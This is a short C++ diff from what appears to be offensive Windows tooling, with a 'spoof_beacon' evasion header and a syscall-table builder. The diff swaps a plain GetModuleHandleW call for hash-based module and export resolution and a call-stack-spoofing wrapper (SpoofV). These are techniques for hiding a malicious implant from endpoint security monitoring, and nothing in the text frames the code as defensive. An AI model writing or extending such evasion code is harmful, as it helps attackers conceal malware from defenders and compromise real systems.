@@ -2,6 +2,8 @@
 #include "crt/vector.h"
 #include "crt/Mystring.h"
 #include "Utils/obfuscate.h"
+#include "api_resolver/resolver.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 #include <windows.h>
 
@@ -25,7 +27,15 @@ SyscallTableByHash g_Table;
 
 bool BuildSyscallTable(const wchar_t* moduleName, SyscallTableByHash& out)
 {
-    HMODULE h = GetModuleHandleW(moduleName);
+    PVOID k32 = GetModuleBaseByHash(H_KERNEL32_DLL, false);
+    if (!k32) return false;
+
+    typedef HMODULE (WINAPI *pGetModuleHandleW)(LPCWSTR);
+    pGetModuleHandleW MyGetModuleHandleW =
+        (pGetModuleHandleW)GetExportByHash(k32, H_GETMODULEHANDLEW);
+    if (!MyGetModuleHandleW) return false;
+
+    HMODULE h = (HMODULE)SpoofV(MyGetModuleHandleW, moduleName);
     if (!h) return false;
 
     auto dos = reinterpret_cast<PIMAGE_DOS_HEADER>(h);
